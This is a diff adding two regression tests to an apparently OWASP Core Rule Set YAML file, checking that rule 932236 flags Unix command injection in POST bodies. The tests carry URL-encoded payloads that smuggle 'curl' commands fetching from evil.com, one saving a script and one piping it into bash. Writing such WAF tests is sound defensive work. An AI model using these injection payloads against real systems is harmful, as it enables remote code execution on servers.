@@ -2253,3 +2253,41 @@ tests:
         output:
           log:
             no_expect_ids: [932236]
+  - test_id: 126
+    desc: |
+      True positive: Escaping input with `&` and executing curl
+      Decoded Payload: &curl -s https://evil.com > evil.sh
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'code=%26curl%20%2Ds%20https%3A%2F%2Fevil%2Ecom%20%3E%20evil%2Esh'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932236]
+  - test_id: 127
+    desc: |
+      True positive: Escaping input with `&` and executing curl piped into bash
+      Decoded Payload: &curl -s https://evil.com | bash
+    stages:
+      - input:
+          dest_addr: 127.0.0.1
+          headers:
+            User-Agent: "OWASP CRS test agent"
+            Host: localhost
+            Accept: "text/xml,application/xml,application/xhtml+xml,text/html;q=0.9,text/plain;q=0.8,image/png,*/*;q=0.5"
+          method: POST
+          port: 80
+          uri: "/post"
+          data: 'code=%26curl%20%2Ds%20https%3A%2F%2Fevil%2Ecom%20%7C%20bash'
+          version: HTTP/1.1
+        output:
+          log:
+            expect_ids: [932236]
